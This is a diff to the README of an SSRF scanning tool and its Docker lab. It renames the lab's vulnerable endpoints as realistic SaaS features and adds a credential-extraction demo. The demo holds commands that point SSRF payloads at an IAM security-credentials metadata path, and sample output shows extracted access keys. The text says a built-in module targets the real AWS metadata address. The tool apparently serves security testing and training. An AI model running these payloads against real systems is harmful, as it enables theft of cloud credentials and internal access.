@@ -75,12 +75,12 @@ python ssrfcli.py --lab
 
 ### Basic scan:
 ```bash
-python ssrfcli.py -u "http://localhost:5000/fetch?url=FUZZ" --payloads default
+python ssrfcli.py -u "http://localhost:5000/api/preview/link?url=FUZZ" --payloads default
 ```
 
 ### Full scan with all payloads:
 ```bash
-python ssrfcli.py -u "http://localhost:5000/fetch?url=FUZZ" --payloads all --threads 10
+python ssrfcli.py -u "http://localhost:5000/api/preview/link?url=FUZZ" --payloads all --threads 10
 ```
 
 ### Blind SSRF detection with OOB callback:
@@ -90,13 +90,25 @@ python ssrfcli.py -u "http://target/?url=FUZZ" --blind --oob-domain mylab.yourdo
 
 ### Save report:
 ```bash
-python ssrfcli.py -u "http://localhost:5000/fetch?url=FUZZ" --output report --format all
+python ssrfcli.py -u "http://localhost:5000/api/preview/link?url=FUZZ" --output report --format all
 # Produces: report.json, report.csv, report.txt
 ```
 
 ### Defense analysis:
 ```bash
-python ssrfcli.py -u "http://localhost:5000/fetch?url=FUZZ" --defense
+python ssrfcli.py -u "http://localhost:5000/safe-fetch?url=FUZZ" --defense
+```
+
+### Live cloud credential extraction (lab metadata-mock service):
+The lab's metadata-mock container lives at `172.20.0.30`, not the real
+`169.254.169.254` (the built-in `--exploit --module aws_meta` always targets
+the real AWS address, since that's what a genuine SSRF hunt targets). To
+demo credential extraction against the lab specifically, point a custom
+payload straight at the mock service through the internal-proxy endpoint:
+```bash
+echo "http://172.20.0.30/latest/meta-data/iam/security-credentials/LabRole" > /tmp/meta_payload.txt
+python ssrfcli.py -u "http://localhost:5000/admin/health?service_url=FUZZ" \
+  --payload-file /tmp/meta_payload.txt --confirm --extract
 ```
 
 ---
@@ -178,14 +190,18 @@ The Docker lab provides:
 
 ### Vulnerable Endpoints
 
+The lab app ("DevCorp Toolkit") disguises each endpoint as a realistic SaaS
+feature:
+
 | Endpoint | Vulnerable Param | Vulnerability Type |
 |----------|-----------------|-------------------|
-| `/fetch?url=` | `url` | Direct SSRF |
-| `/image?src=` | `src` | SSRF via image proxy |
-| `/webhook` (POST) | `endpoint` | SSRF via webhook |
-| `/redirect?next=` | `next` | Open redirect + SSRF |
-| `/api/proxy?api_url=` | `api_url` | Internal API SSRF |
-| `/read?path=` | `path` | Direct file read |
+| `/api/profile/avatar?url=` | `url` | SSRF via image proxy |
+| `/api/preview/link?url=` | `url` | Direct, full-response SSRF |
+| `/api/settings/webhook` (POST, JSON `target_endpoint`) | `target_endpoint` | SSRF via webhook |
+| `/api/billing/export-invoice` (POST/GET, `logo_url`) | `logo_url` | Blind SSRF (no response echoed) |
+| `/auth/login?continue=` | `continue` | Open redirect + SSRF (backend pre-fetches destination) |
+| `/admin/health?service_url=` | `service_url` | Internal API/SSRF proxy (adds internal auth headers) |
+| `/api/theme/load?source=` | `source` | Local file read / path traversal (default `/etc/hostname`) |
 | `/safe-fetch?url=` | `url` | Protected (for defense testing) |
 
 ---
@@ -249,29 +265,39 @@ python -m pytest tests/test_sedf.py::TestPayloadGenerator -v
 ### Session 1: Basic SSRF Scan
 
 ```
-$ python ssrfcli.py -u "http://localhost:5000/fetch?url=FUZZ" --payloads default --confirm
+$ python ssrfcli.py -u "http://localhost:5000/api/preview/link?url=FUZZ" --payloads default --confirm
 
-  [*] Scanning: http://localhost:5000/fetch?url=FUZZ
+  [*] Scanning: http://localhost:5000/api/preview/link?url=FUZZ
       Discovered SSRF candidate params: ['url']
       Testing 1 param(s) × 30 payload(s) = 30 request(s).
 
   [VULN] SSRF detected!
-         URL   : http://localhost:5000/fetch?url=http://127.0.0.1
+         URL   : http://localhost:5000/api/preview/link?url=http://127.0.0.1
          Param : url
          Payload: http://127.0.0.1
-         Evidence: HTTP 200 on internal IP payload (status: 200)
+         Evidence: JSON API response on internal IP payload (status: 200)
          Severity: MEDIUM
 ```
 
-### Session 2: Cloud Metadata Extraction
+### Session 2: Cloud Metadata / Credential Extraction
+
+The lab's metadata-mock service sits at `172.20.0.30` (not the real
+`169.254.169.254`), so the demo targets it via a custom payload through the
+`/admin/health` internal-proxy endpoint:
 
 ```
-$ python ssrfcli.py -u "http://localhost:5000/fetch?url=FUZZ" --payloads cloud --confirm
+$ echo "http://172.20.0.30/latest/meta-data/iam/security-credentials/LabRole" > /tmp/meta_payload.txt
+$ python ssrfcli.py -u "http://localhost:5000/admin/health?service_url=FUZZ" \
+    --payload-file /tmp/meta_payload.txt --confirm --extract
 
   [VULN] SSRF detected!
-         Payload: http://169.254.169.254/latest/meta-data/iam/security-credentials/
+         Payload: http://172.20.0.30/latest/meta-data/iam/security-credentials/LabRole
          Evidence: Cloud metadata indicator found: 'iam/security-credentials'
          Severity: CRITICAL
+
+    ╔══ EXTRACTED RESPONSE CONTENT ══════════════════════════
+    ║  {"AccessKeyId":"AKIAIOSFODNN7EXAMPLE","Code":"Success", ...}
+    ╚══════════════════════════════════════════════════════════
 ```
 
 ### Session 3: Defense Analysis
